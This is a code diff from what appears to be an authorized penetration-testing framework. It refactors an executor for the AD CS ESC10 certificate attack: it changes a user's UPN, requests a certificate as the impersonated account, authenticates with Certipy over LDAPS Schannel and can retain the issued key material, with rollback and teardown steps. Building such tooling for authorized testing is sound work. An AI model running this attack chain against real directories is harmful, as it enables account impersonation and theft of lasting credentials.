@@ -33,6 +33,7 @@ _SCHANNEL_ID = re.compile(r"Authenticated to [^\n]+ as:\s*['\"]?u:([^'\"\s]+)", 
 
 class ADCSESC10Executor(ADCSESC1Executor):
     technique = "ADCS-ESC10"
+    mapping_method = "schannel"
     retention_supported = True
     verified_recipe = True  # proved with an authorized lab fixture; the default test principal lacks self-UPN write
     recovers_credentials = False
@@ -144,6 +145,39 @@ class ADCSESC10Executor(ADCSESC1Executor):
         with self._identity_binding(ctx, v) as binding:
             return self._execute_bound(ctx, finding, params, binding)
 
+    def _issued_certificate_matches(self, output, target_upn):
+        """Recipe-specific certificate condition beyond issuance and UPN."""
+        return True
+
+    def _prove_certificate(self, ctx, v, pfx, target_upn, out_dir, steps, errors, artifact):
+        """Return (proved, cache path, terminal predicate clause)."""
+        cfg = ctx.config
+        argv = ["certipy-ad", "auth", "-pfx", pfx, "-dc-ip", cfg.dc_ip,
+                "-ldap-shell", "-ldap-scheme", "ldaps"]
+        res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir),
+                             input_data="exit\n")
+        output = (res.stdout or "") + (res.stderr or "")
+        san = _SAN_UPN.search(output)
+        mapped = _SCHANNEL_ID.search(output)
+        target_sam = self._sam(v["impersonate"])
+        # Certipy can render one or several literal backslashes between the
+        # NetBIOS domain and SAM name. Treat only that separator run as syntax.
+        mapped_parts = re.split(r"\\+", mapped.group(1)) if mapped else []
+        mapped_domain, mapped_sam = (mapped_parts if len(mapped_parts) == 2
+                                     else ("", ""))
+        auth_ok = (res.returncode == 0 and san is not None and mapped is not None
+                   and san.group(1).casefold() == target_upn.casefold()
+                   and mapped_domain.casefold() in
+                   {cfg.domain.casefold(), cfg.netbios.casefold()}
+                   and mapped_sam.casefold() == target_sam.casefold())
+        steps.append(StepRecord("schannel_auth", auth_ok, redact_argv(argv), res.returncode))
+        if not auth_ok:
+            errors.append("schannel_mapping_not_proved")
+        return auth_ok, None, f"mapped over LDAPS Schannel to {target_sam}@{cfg.domain}"
+
+    def _retain_proved_material(self, ctx, principal, pfx, ccache):
+        return self._retained_pfx(ctx, principal, pfx)
+
     def _execute_bound(self, ctx, finding, params, binding):
         cfg, v = ctx.config, values(params)
         artifact = {}
@@ -220,7 +254,8 @@ class ADCSESC10Executor(ADCSESC1Executor):
         cert_upn = _CERT_UPN.search(output)
         issued = (res.returncode == 0 and bool(_RE_REQ_ISSUED.search(output))
                   and cert_upn is not None
-                  and cert_upn.group(1).casefold() == target_upn.casefold())
+                  and cert_upn.group(1).casefold() == target_upn.casefold()
+                  and self._issued_certificate_matches(output, target_upn))
         pfx = self._parse_pfx(output, out_dir, v["impersonate"])
         serial = self._parse_serial(output)
         ctx._pending_teardown.update(pfx=pfx, serial=serial)
@@ -234,33 +269,17 @@ class ADCSESC10Executor(ADCSESC1Executor):
             errors.append("upn_restore_unverified")
             return finish()
 
-        argv = ["certipy-ad", "auth", "-pfx", pfx, "-dc-ip", cfg.dc_ip,
-                "-ldap-shell", "-ldap-scheme", "ldaps"]
-        res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir),
-                             input_data="exit\n")
-        output = (res.stdout or "") + (res.stderr or "")
-        san = _SAN_UPN.search(output)
-        mapped = _SCHANNEL_ID.search(output)
+        auth_ok, ccache, proof_clause = self._prove_certificate(
+            ctx, v, pfx, target_upn, out_dir, steps, errors, artifact)
+        if ccache:
+            ctx._pending_teardown["ccache"] = ccache
         target_sam = self._sam(v["impersonate"])
-        # Certipy can render one or several literal backslashes between the
-        # NetBIOS domain and SAM name. Treat only that separator run as syntax.
-        mapped_parts = re.split(r"\\+", mapped.group(1)) if mapped else []
-        mapped_domain, mapped_sam = (mapped_parts if len(mapped_parts) == 2
-                                     else ("", ""))
-        auth_ok = (res.returncode == 0 and san is not None and mapped is not None
-                   and san.group(1).casefold() == target_upn.casefold()
-                   and mapped_domain.casefold() in
-                   {cfg.domain.casefold(), cfg.netbios.casefold()}
-                   and mapped_sam.casefold() == target_sam.casefold())
-        steps.append(StepRecord("schannel_auth", auth_ok, redact_argv(argv), res.returncode))
-        if not auth_ok:
-            errors.append("schannel_mapping_not_proved")
 
         retained = False
         if cfg.retain_access and auth_ok:
             try:
-                artifact["_retained_credentials"] = self._retained_pfx(
-                    ctx, v["impersonate"], pfx)
+                artifact["_retained_credentials"] = self._retain_proved_material(
+                    ctx, v["impersonate"], pfx, ccache)
             except (OSError, ValueError, TypeError):
                 errors.append("retention_persistence_failed")
             else:
@@ -270,9 +289,9 @@ class ADCSESC10Executor(ADCSESC1Executor):
         key_ok = True if retained else self._destroy_key_material(paths, steps)
         mutation["rollback"].update(
             performed=True, verified=bool(restored and key_ok),
-            method=("restore original UPN with read-back; retain proved PFX"
+            method=("restore original UPN with read-back; retain proved key material"
                     if retained else
-                    "restore original UPN with read-back + destroy issued PFX"))
+                    "restore original UPN with read-back + destroy issued key material"))
         if not mutation["rollback"]["verified"]:
             errors.append("rollback_unverified")
         if serial and not retained:
@@ -280,10 +299,10 @@ class ADCSESC10Executor(ADCSESC1Executor):
         terminal = proof.build_terminal_fact(
             self.terminal_kind, ok=auth_ok, impersonated=v["impersonate"],
             predicate=(f"after restoring the original UPN of {sam}, a certificate "
-                       f"issued by {v['ca']} mapped over LDAPS Schannel to "
-                       f"{target_sam}@{cfg.domain}"),
-            proof_token=proof.proof_token("ADCS-ESC10", cfg.domain, v["ca"],
-                                          v["template"], target_sam, "schannel"),
+                       f"issued by {v['ca']} {proof_clause}"),
+            proof_token=proof.proof_token(self.technique, cfg.domain, v["ca"],
+                                          v["template"], target_sam,
+                                          self.mapping_method),
             extra={"ca": v["ca"], "template": v["template"], "ca_host": v["ca_host"]},
         )
         return finish(terminal, bool(auth_ok and mutation["rollback"]["verified"]
@@ -294,4 +313,4 @@ class ADCSESC10Executor(ADCSESC1Executor):
         keys = (self._destroy_key_material(key_material_paths(obligation), [])
                 if obligation.get("request_started") else True)
         return {"performed": True, "verified": bool(restored and keys),
-                "method": "restore original UPN with read-back + destroy issued PFX"}
+                "method": "restore original UPN with read-back + destroy issued key material"}
